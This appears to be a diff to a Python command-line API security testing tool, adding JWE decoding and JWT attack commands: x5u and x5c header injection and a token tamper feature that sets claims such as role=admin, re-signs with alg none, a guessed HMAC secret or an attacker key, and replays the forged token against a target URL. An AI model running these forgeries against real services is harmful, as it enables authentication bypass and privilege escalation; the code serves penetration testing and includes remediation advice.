@@ -27,10 +27,12 @@ from utils.jwt_utils import (
     JWT_PAYLOAD_COLOR,
     JWT_SIGNATURE_COLOR,
     colorize_jwt,
+    decode_jwe,
     decode_jwt,
     encode_jwt,
     generate_ec_keypair,
     generate_rsa_keypair,
+    is_jwe,
     parse_raw_request,
     print_jwt_info,
     read_vector_file,
@@ -199,6 +201,22 @@ def jwt_decode_cmd(ctx, token):
       python apileaks.py jwt decode eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9...
     """
     try:
+        # Encrypted JWT (JWE, 5 segments) — decode structure, never decrypt.
+        if is_jwe(token):
+            jwe = decode_jwe(token)
+            click.echo("🔒 Detected a JWE (encrypted JWT) — showing structure only.")
+            click.echo(f"📋 Protected Header: {json.dumps(jwe['header'])}")
+            click.echo(f"   alg (key mgmt): {jwe['alg'] or '(none)'}")
+            click.echo(f"   enc (content):  {jwe['enc'] or '(none)'}")
+            if jwe["warnings"]:
+                click.echo("\n⚠  Security notes:")
+                for w in jwe["warnings"]:
+                    click.echo(f"  • {w}")
+            click.echo("\n📄 JSON Output:")
+            click.echo("-" * 20)
+            click.echo(json.dumps(jwe, indent=2))
+            return
+
         decoded = decode_jwt(token)
         print_jwt_info(decoded)
 
@@ -1930,3 +1948,231 @@ def jwt_login(ctx, url, body, method, header, token_field, save, no_ssl_verify, 
     except Exception as exc:
         click.echo(f"❌ Unexpected error: {exc}", err=True)
         sys.exit(1)
+
+
+def _parse_headers_or_exit(header: tuple) -> dict:
+    """Parse repeatable ``-H "Name: Value"`` options into a dict, or exit(1)."""
+    parsed: dict[str, str] = {}
+    for h in header:
+        if ":" not in h:
+            click.echo(f"❌ Invalid header format: {h}. Use 'Name: Value' format.", err=True)
+            sys.exit(1)
+        name, value = h.split(":", 1)
+        parsed[name.strip()] = value.strip()
+    return parsed
+
+
+@jwt.command("test-x5u")
+@click.argument("token")
+@click.option("--url", "-u", help="Target URL to test x5u injection against (optional)")
+@click.option("--header", "-H", multiple=True, help='Custom header ("Name: Value")')
+@click.option("--data", "-d", help="POST data for endpoint testing")
+@click.option("--timeout", default=30, help="Request timeout in seconds (default: 30)")
+@click.pass_context
+def jwt_test_x5u(ctx, token, url, header, data, timeout):
+    """Test x5u (X.509 URL) header injection.
+
+    Points ``x5u`` at an attacker-controlled certificate and signs with the
+    matching attacker RSA key. A server that fetches the x5u cert and verifies
+    against it (instead of pinning its own key) accepts the forged token.
+    """
+    try:
+        click.echo("🔍 x5u (X.509 URL) Header Injection Attack")
+        click.echo("🔥 SEVERITY: HIGH - Attacker-controlled key source\n")
+        custom_headers = _parse_headers_or_exit(header)
+        decoded = decode_jwt(token)
+        click.echo(f"📋 Original Header: {json.dumps(decoded['header'])}")
+        click.echo(f"📋 Original Payload: {json.dumps(decoded['payload'])}\n")
+        _run_jwt_vector(token, AttackType.X5U_INJECTION, url, custom_headers, data, timeout)
+        click.echo("\n💡 REMEDIATION:")
+        click.echo("• Never fetch keys from a user-controlled x5u URL")
+        click.echo("• Allowlist trusted certificate endpoints; pin the CA")
+        click.echo("• Reject tokens carrying jwk, jku, x5u, or x5c headers")
+    except Exception as e:
+        click.echo(f"❌ Error: {e}", err=True)
+        sys.exit(1)
+
+
+@jwt.command("test-x5c")
+@click.argument("token")
+@click.option("--url", "-u", help="Target URL to test x5c injection against (optional)")
+@click.option("--header", "-H", multiple=True, help='Custom header ("Name: Value")')
+@click.option("--data", "-d", help="POST data for endpoint testing")
+@click.option("--timeout", default=30, help="Request timeout in seconds (default: 30)")
+@click.pass_context
+def jwt_test_x5c(ctx, token, url, header, data, timeout):
+    """Test x5c (X.509 cert chain) header injection.
+
+    Embeds an attacker self-signed certificate in the ``x5c`` header array and
+    signs with the matching attacker RSA key. A server that trusts the embedded
+    chain without validating it against a trust store accepts the forged token.
+    """
+    try:
+        click.echo("🔍 x5c (X.509 Cert Chain) Header Injection Attack")
+        click.echo("🔥 SEVERITY: HIGH - Embedded attacker certificate\n")
+        custom_headers = _parse_headers_or_exit(header)
+        decoded = decode_jwt(token)
+        click.echo(f"📋 Original Header: {json.dumps(decoded['header'])}")
+        click.echo(f"📋 Original Payload: {json.dumps(decoded['payload'])}\n")
+        _run_jwt_vector(token, AttackType.X5C_INJECTION, url, custom_headers, data, timeout)
+        click.echo("\n💡 REMEDIATION:")
+        click.echo("• Validate x5c chains against a trusted CA store")
+        click.echo("• Never trust a self-signed cert embedded in the token")
+        click.echo("• Reject tokens carrying jwk, jku, x5u, or x5c headers")
+    except Exception as e:
+        click.echo(f"❌ Error: {e}", err=True)
+        sys.exit(1)
+
+
+@jwt.command("tamper")
+@click.argument("token")
+@click.option(
+    "--set",
+    "set_claims",
+    multiple=True,
+    metavar="CLAIM=VALUE",
+    help="Set/override a payload claim (repeatable). Value is parsed as JSON if valid, else string.",
+)
+@click.option(
+    "--set-header",
+    "set_headers",
+    multiple=True,
+    metavar="NAME=VALUE",
+    help="Set/override a header field (repeatable).",
+)
+@click.option(
+    "--delete",
+    "delete_claims",
+    multiple=True,
+    metavar="CLAIM",
+    help="Delete a payload claim (repeatable).",
+)
+@click.option(
+    "--sign",
+    type=click.Choice(["none", "hs256", "rs256"]),
+    default="none",
+    help="How to re-sign the tampered token (default: none).",
+)
+@click.option("--secret", default="secret", help="HMAC secret for --sign hs256.")
+@click.option(
+    "--key",
+    "key_file",
+    type=click.Path(exists=True, dir_okay=False),
+    help="RSA private key PEM file for --sign rs256.",
+)
+@click.option("--url", "-u", help="Optionally replay the tampered token against this URL.")
+@click.option("--method", "-X", default="GET", help="HTTP method for --url replay (default: GET).")
+@click.option(
+    "--header", "-H", multiple=True, help='Custom header for --url replay ("Name: Value").'
+)
+@click.option("--timeout", default=30, help="Request timeout in seconds (default: 30).")
+@click.option("--no-ssl-verify", is_flag=True, help="Disable TLS verification for --url replay.")
+@click.pass_context
+def jwt_tamper(
+    ctx,
+    token,
+    set_claims,
+    set_headers,
+    delete_claims,
+    sign,
+    secret,
+    key_file,
+    url,
+    method,
+    header,
+    timeout,
+    no_ssl_verify,
+):
+    """Tamper a JWT's claims/headers and re-sign it (optionally replay live).
+
+    \b
+    Examples:
+      python apileaks.py jwt tamper TOKEN --set role=admin --sign none
+      python apileaks.py jwt tamper TOKEN --set '"sub"=victim' --set exp=9999999999 \\
+        --sign hs256 --secret secret
+      python apileaks.py jwt tamper TOKEN --set role=admin --sign rs256 --key priv.pem \\
+        --url https://api.example.com/admin
+    """
+    try:
+        decoded = decode_jwt(token)
+        new_header = dict(decoded["header"])
+        new_payload = dict(decoded["payload"])
+
+        def _coerce(raw: str):
+            try:
+                return json.loads(raw)
+            except Exception:
+                return raw
+
+        for item in set_claims:
+            if "=" not in item:
+                click.echo(f"❌ Invalid --set '{item}'. Use CLAIM=VALUE.", err=True)
+                sys.exit(1)
+            k, v = item.split("=", 1)
+            new_payload[k.strip()] = _coerce(v)
+        for item in set_headers:
+            if "=" not in item:
+                click.echo(f"❌ Invalid --set-header '{item}'. Use NAME=VALUE.", err=True)
+                sys.exit(1)
+            k, v = item.split("=", 1)
+            new_header[k.strip()] = _coerce(v)
+        for claim in delete_claims:
+            new_payload.pop(claim.strip(), None)
+
+        tampered = _sign_tampered(new_header, new_payload, sign, secret, key_file)
+
+        click.echo("🔧 Tampered token:")
+        click.echo(tampered)
+        signed_header = decode_jwt(tampered)["header"]
+        click.echo(f"\n📋 Header:  {json.dumps(signed_header)}")
+        click.echo(f"📋 Payload: {json.dumps(new_payload)}")
+
+        if url:
+            _replay_tampered(token, tampered, url, method, header, timeout, not no_ssl_verify)
+    except Exception as e:
+        click.echo(f"❌ Error: {e}", err=True)
+        sys.exit(1)
+
+
+def _sign_tampered(header: dict, payload: dict, sign: str, secret: str, key_file) -> str:
+    """Re-sign a tampered header/payload per the chosen scheme."""
+    header = dict(header)
+    if sign == "none":
+        header["alg"] = "none"
+        return encode_jwt(header, payload, "")
+    if sign == "hs256":
+        header["alg"] = "HS256"
+        return encode_jwt(header, payload, secret)
+    # rs256
+    if not key_file:
+        raise click.UsageError("--sign rs256 requires --key PRIVATE_KEY.pem")
+    from pathlib import Path
+
+    from utils.jwt_utils import encode_jwt_rsa, load_rsa_private_key_pem
+
+    priv = load_rsa_private_key_pem(Path(key_file).read_text(encoding="utf-8"))
+    header["alg"] = "RS256"
+    return encode_jwt_rsa(header, payload, priv)
+
+
+def _replay_tampered(original, tampered, url, method, header, timeout, verify_ssl) -> None:
+    """Send the original then tampered token to ``url`` and compare responses."""
+    import httpx
+
+    custom = _parse_headers_or_exit(header)
+
+    def _send(tok: str):
+        headers = {**custom, "Authorization": f"Bearer {tok}"}
+        with httpx.Client(verify=verify_ssl, timeout=timeout) as client:
+            r = client.request(method.upper(), url, headers=headers)
+            return r.status_code, len(r.content)
+
+    click.echo(f"\n🌐 Replaying against {url} ({method.upper()})")
+    base_status, base_len = _send(original)
+    tam_status, tam_len = _send(tampered)
+    click.echo(f"  baseline (original): {base_status}  len={base_len}")
+    click.echo(f"  tampered:            {tam_status}  len={tam_len}")
+    if tam_status < 400:
+        click.echo("  ⚠  Tampered token was ACCEPTED (status < 400) — likely vulnerable.")
+    else:
+        click.echo("  ✓ Tampered token rejected.")
